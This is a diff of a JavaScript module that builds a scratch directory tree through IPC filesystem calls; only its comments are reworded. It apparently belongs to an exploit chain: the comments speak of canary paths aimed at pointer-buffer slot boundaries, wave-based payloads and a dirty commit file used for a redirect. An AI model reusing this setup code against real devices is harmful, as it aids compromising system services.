@@ -1,9 +1,14 @@
-// Scratch directory lifecycle for wave-based payloads.
-// Depends on: filesystem.js (ipcCreateDirectory, ipcCreateFile, ipcOpenFile,
-//   ipcDeleteDirectoryRecursively, ipcCommit), format.js (hex32)
+/*
+ * Scratch directory lifecycle for wave-based payloads.
+ *
+ * Depends on filesystem.js (ipcCreateDirectory, ipcCreateFile, ipcOpenFile,
+ * ipcDeleteDirectoryRecursively, ipcCommit) and format.js (hex32).
+ */
 
-// Pad a path prefix to exactly `length` characters using nested directories.
-// Used to build canary paths that hit specific pointer-buffer slot boundaries.
+/*
+ * Pad a path prefix to exactly `length` characters by nesting directories inside
+ * it. The canary paths use this to land on a specific pointer-buffer slot boundary.
+ */
 function normalizedPath(prefix, length) {
     var text = prefix;
     while (text.length < length) {
@@ -19,7 +24,9 @@ function normalizedPath(prefix, length) {
 }
 
 /**
- * Create the canary, span markers, selected directory, and dirty commit file.
+ * Create the canary chain, the span markers, the selected directory and the dirty
+ * commit file.
+ *
  * @param {number} handle Filesystem handle.
  * @param {object} config Paths, target canary length, dirty-file size, and span directory names.
  * @returns {object} Setup result, including created paths and diagnostics.
@@ -37,7 +44,7 @@ function createScratchTree(handle, config) {
     // Root directory
     var rootRc = ipcCreateDirectory(handle, config.scratchDir);
 
-    // Canary chain: nested directories + final file
+    // Canary chain: nested directories, then the file at the end.
     var parts = canaryPath.slice(1).split("/");
     var mkOk = 0, mkErr = 0, mkSamples = [];
     for (var i = 2; i < parts.length; i++) {
@@ -56,7 +63,7 @@ function createScratchTree(handle, config) {
     }
     var canaryRc = ipcCreateFile(handle, canaryPath, 1);
     logs.push("canary mkdir=" + mkOk + "/" + (parts.length - 2) + " err=" + mkErr + " root=" + hex32(rootRc) +
-        " errors=[" + mkSamples.join("; ") + "]" + " create=" + hex32(canaryRc));
+        " errors=[" + mkSamples.join("; ") + "] create=" + hex32(canaryRc));
 
     // Span marker tree
     var spanDirs = [config.scratchDir];
@@ -77,7 +84,7 @@ function createScratchTree(handle, config) {
     var markerRc = ipcCreateFile(handle, markerPath, 1);
     logs.push("span mkdir=" + spanOk + "/" + spanDirs.length + " marker=" + hex32(markerRc));
 
-    // Selected directory (for positive profile canary redirect)
+    // Selected directory, used to redirect the canary under the positive profile.
     var selectedDir = config.scratchDir + "/selected";
     var selRc = ipcCreateDirectory(handle, selectedDir);
     logs.push("selected=" + hex32(selRc) + " ready=" + (selRc === 0));
@@ -99,9 +106,12 @@ function createScratchTree(handle, config) {
     };
 }
 
-// Write dirtyFileSize bytes to the dirty file (open, write, close cycle).
-// writeBuf: pre-allocated buffer of at least dirtyFileSize bytes, filled.
-// writePkt: pre-allocated packet buffer (allocPage(0x2000)).
+/*
+ * Write dirtyFileSize bytes to the dirty file: open it, write, then close it.
+ *
+ * writeBuf is a pre-filled buffer of at least dirtyFileSize bytes, and writePkt a
+ * packet buffer from allocPage(0x2000).
+ */
 function writeDirtyData(handle, dirtyFilePath, dirtyFileSize, writeBuf, writePkt) {
     var writer = ipcOpenFile(handle, dirtyFilePath, 3);
 
@@ -109,8 +119,10 @@ function writeDirtyData(handle, dirtyFilePath, dirtyFileSize, writeBuf, writePkt
         return false;
     }
 
-    // Three u64 CMIF inputs (offset, write option, size): 14 raw words,
-    // matching packet() in both reference ports.
+    /*
+     * Three u64 CMIF inputs (offset, write option, size), which is 14 raw words:
+     * the same shape packet() produces in both reference ports.
+     */
     prepPacket(writePkt, (4 | (1 << 20)) >>> 0, 0x0E, []);
     write32(writePkt + 8n, BigInt(dirtyFileSize));
     write32(writePkt + 12n, BigInt(Number(writeBuf & 0xFFFFFFFFn)));
